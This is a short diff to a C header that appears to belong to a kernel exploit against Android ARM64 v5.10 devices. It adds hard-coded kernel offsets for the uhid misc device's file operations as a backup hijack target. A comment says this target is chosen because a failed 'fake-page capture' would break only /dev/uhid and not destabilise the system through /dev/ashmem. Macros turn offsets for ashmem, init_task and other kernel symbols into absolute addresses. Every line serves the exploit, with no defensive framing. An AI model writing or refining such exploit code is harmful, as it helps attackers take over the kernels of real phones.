@@ -33,6 +33,12 @@
 /* ---- ashmem dispatch functions (CFI jump targets for v5.10 ARM64 Android) ---- */
 #define ASHMEM_MISC_FOPS_OFF 0x03b02ac8ULL /* &ashmem_misc.fops */
 #define ASHMEM_FOPS_OFF 0x02ed3490ULL      /* &ashmem_fops           */
+/* Spare misc target (uhid): same miscdevice/ashmem-open trick, but a failed
+ * fake-page capture only leaves /dev/uhid broken instead of poisoning
+ * /dev/ashmem (system-wide instability).  Offsets from target kallsyms:
+ *   uhid_misc = 0x...37c618 (+0x10 fops), uhid_fops = 0x...746aa0. */
+#define UHID_MISC_FOPS_OFF 0x03afc628ULL   /* &uhid_misc.fops        */
+#define UHID_FOPS_OFF 0x02ec6aa0ULL        /* &uhid_fops             */
 
 /* Function addresses (raw entry points) */
 #define ASHMEM_IOCTL_OFF 0x0110f754ULL        /* ashmem_ioctl           */
@@ -206,6 +212,8 @@
 /* ---- Convenience macros (absolute addresses) ---- */
 #define ASHMEM_MISC_FOPS (KIMAGE_TEXT_BASE + ASHMEM_MISC_FOPS_OFF)
 #define ASHMEM_FOPS (KIMAGE_TEXT_BASE + ASHMEM_FOPS_OFF)
+#define UHID_MISC_FOPS (KIMAGE_TEXT_BASE + UHID_MISC_FOPS_OFF)
+#define UHID_FOPS (KIMAGE_TEXT_BASE + UHID_FOPS_OFF)
 #define CONFIGFS_READ_ITER (KIMAGE_TEXT_BASE + CONFIGFS_READ_ITER_OFF)
 #define NOOP_LLSEEK (KIMAGE_TEXT_BASE + NOOP_LLSEEK_OFF)
 #define INIT_TASK (KIMAGE_TEXT_BASE + INIT_TASK_OFF)
